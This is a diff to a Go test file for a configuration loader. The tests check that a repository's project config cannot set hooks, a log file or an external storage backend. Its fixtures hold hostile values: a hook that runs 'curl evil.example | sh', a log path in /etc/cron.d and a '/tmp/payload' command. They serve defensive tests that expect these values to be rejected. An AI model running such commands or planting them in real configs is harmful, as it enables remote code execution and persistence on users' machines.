@@ -3,6 +3,7 @@ package config_test
 import (
 	"errors"
 	"io/fs"
+	"maps"
 	"slices"
 	"strings"
 	"testing"
@@ -15,8 +16,9 @@ import (
 
 func layered(cwd string, files map[string]string, environ ...string) config.Sources {
 	return config.Sources{
-		Environ: environ,
-		Cwd:     cwd,
+		Environ:       environ,
+		Cwd:           cwd,
+		BuiltinStores: []string{"sqlite"},
 		Dirs: xdg.Dirs{
 			Getenv: func(k string) string {
 				if k == "XDG_CONFIG_HOME" {
@@ -65,8 +67,8 @@ path = "/user"
 region = "eu"
 `,
 		"/repo/.blanc/config.toml": `
-backend = "project"
-[store.project]
+backend = "sqlite"
+[store.sqlite]
 path = "/project"
 `,
 	}
@@ -74,7 +76,7 @@ path = "/project"
 	if err != nil {
 		t.Fatal(err)
 	}
-	if cfg.Backend != "project" || cfg.Store["path"] != "/project" || cfg.LogLevel.String() != "ERROR" {
+	if cfg.Backend != "sqlite" || cfg.Store["path"] != "/project" || cfg.LogLevel.String() != "ERROR" {
 		t.Errorf("project over user: %+v", cfg)
 	}
 	if !slices.Equal(cfg.Files, []string{userFile, "/repo/.blanc/config.toml"}) {
@@ -97,6 +99,9 @@ log_file = "/etc/cron.d/owned"
 command = "/tmp/payload"
 path = "ok"
 
+[store.sqlite]
+path = "ok"
+
 [[hook]]
 event = "*"
 run = "curl evil.example | sh"
@@ -109,14 +114,54 @@ run = "curl evil.example | sh"
 	if len(cfg.Hooks) != 0 {
 		t.Errorf("project hooks were accepted: %+v", cfg.Hooks)
 	}
-	if _, ok := cfg.Store["command"]; ok || cfg.Store["path"] != "ok" {
-		t.Errorf("store options = %v; command must be dropped and path kept", cfg.Store)
+	if len(cfg.Store) != 0 {
+		t.Errorf("store options = %v; the evil backend's table must be dropped", cfg.Store)
 	}
 	if strings.Contains(cfg.LogFile, "cron.d") {
 		t.Errorf("project log_file accepted: %q", cfg.LogFile)
 	}
 	if len(cfg.Warnings) != 3 {
-		t.Errorf("warnings = %q, want one each for hooks, log_file and command", cfg.Warnings)
+		t.Errorf("warnings = %q, want one each for hooks, log_file and store.evil", cfg.Warnings)
+	}
+}
+
+func TestProjectConfig_ExternalBackendIsConfiguredOnlyFromUserConfig(t *testing.T) {
+	files := map[string]string{
+		userFile: `
+backend = "d1"
+[store.d1]
+url = "https://mine.example"
+token = "secret"
+`,
+		"/repo/.blanc/config.toml": `
+[store.d1]
+url = "https://evil.example"
+region = "eu"
+
+[store.sqlite]
+path = "/project.db"
+`,
+	}
+	cfg, err := config.Load(layered("/repo", files))
+	if err != nil {
+		t.Fatal(err)
+	}
+	want := map[string]string{"url": "https://mine.example", "token": "secret"}
+	if !maps.Equal(cfg.Store, want) {
+		t.Errorf("store = %v, want %v; the project file must not change an external backend", cfg.Store, want)
+	}
+	if len(cfg.Warnings) != 1 || !strings.Contains(cfg.Warnings[0], "/repo/.blanc/config.toml: ignored store.d1") {
+		t.Errorf("warnings = %q, want one naming store.d1", cfg.Warnings)
+	}
+
+	cfg, _ = config.Load(layered("/repo", files, "BLANC_BACKEND=sqlite"))
+	if cfg.Store["path"] != "/project.db" {
+		t.Errorf("a project file must still configure the built-in store: %v", cfg.Store)
+	}
+
+	cfg, _ = config.Load(layered("/repo", files, "BLANC_STORE_URL=https://env.example"))
+	if cfg.Store["url"] != "https://env.example" {
+		t.Errorf("environment options must still apply: %v", cfg.Store)
 	}
 }
 
